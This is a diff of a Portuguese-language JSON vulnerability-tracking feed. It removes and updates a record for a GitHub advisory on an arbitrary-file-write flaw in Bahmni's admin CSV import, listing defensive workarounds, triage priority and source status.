-      "description": "### Impact\nInsufficient validation of input paths during the admin CSV import process allows for potential arbitrary file write.\n\n### Patches\nPatches should be applied to bahmnicore-omod versions 0.93 and above.\n\n### Workarounds\n1. On the ingress-controller or proxy block/restrict access to /openmrs/ws/rest/v1/bahmnicore/admin/upload/* onto trusted IP addresses. \n2. Until application of the patched version, remove access to Bahmni frontend \"Admin Page\" and also review list of user access, although the backend API is still exposed. \n3. Audit Access: Review and restrict access to the Admin CSV import to only essential personnel. \n4. Monitor Logs: Closely monitor system and application logs for unusual activity, particularly around data-access and file-upload endpoints.",
-      "source": "GitHub Security Advisories",
-      "source_url": "https://github.com/advisories/GHSA-pmw7-2mfv-4592",
-      "published": "2026-12-01T17:30:00+00:00",
-      "cvss": null,
-      "severity": "high",
-      "products": "Não informado na fonte",
-      "versions": "Consultar versões e CPE na fonte original",
-      "exploited": "Não confirmado",
-      "remediation": "Não informado na fonte",
-      "verification": "Registro publicado pela fonte consultada",
-      "stack_match": [],
-      "priority": "P4",
-      "recommended_action": "Manter em acompanhamento e verificar se o produto existe no ambiente.",
-      "hunting": "Pesquisar CVE-2026-63194 nos logs de firewall, EDR, servidores e telemetria disponível.",
-      "ghsa": "GHSA-pmw7-2mfv-4592",
-      "sources": [
-        "GitHub Security Advisories"
-      ],
-      "first_seen": "2026-12-02T16:51:19.020307+00:00",
-      "last_seen": "2026-12-02T17:24:36.599044+00:00",
+      "last_seen": "2026-12-02T19:33:41.206599+00:00",
       "status": "Novo"
     }
   ],
   "source_status": {
     "CISA KEV": "OK — 0 registros",
     "NVD": "FALHA — RuntimeError: NVD HTTP 404: ",
-    "GitHub Security Advisories": "OK — 79 registros"
+    "GitHub Security Advisories": "OK — 53 registros"
   }
 }
